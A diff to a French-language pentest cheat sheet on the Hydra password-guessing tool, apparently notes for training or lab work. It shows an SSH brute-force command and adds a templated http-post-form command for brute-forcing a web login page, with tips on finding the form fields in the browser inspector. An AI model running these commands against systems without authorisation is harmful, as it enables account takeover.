@@ -10,6 +10,12 @@ hydra -l username -P wordlist.txt ssh://192.168.1.100
 _Simplement remplacer `ssh` par `ftp`_
 
 ### HTTP
-_Simplement remplacer `ssh` par `http-get`_
+_Remplacer `ssh` par `http-get`_
+Si le site est bloqué, on pourra aussi tester la commandes suivante:
+```
+hydra -l username -P wordlist.txt <IP_cible> http-post-form "<localisation_page_log>:log=^USER^&pwd=^PASS^&<toute_information_sur_site>:F=<message_erreur>"
+``` 
+Cette dernière command tente de bruteforce un accès depuis une page de connexion. Pour obtenir les informations sur la page, utiliser l'inspecteur du navigateur web (puis Network, et regarder dans les détails de la request).
+
 
 [Hydra notes](https://github.com/gnebbia/hydra_notes)
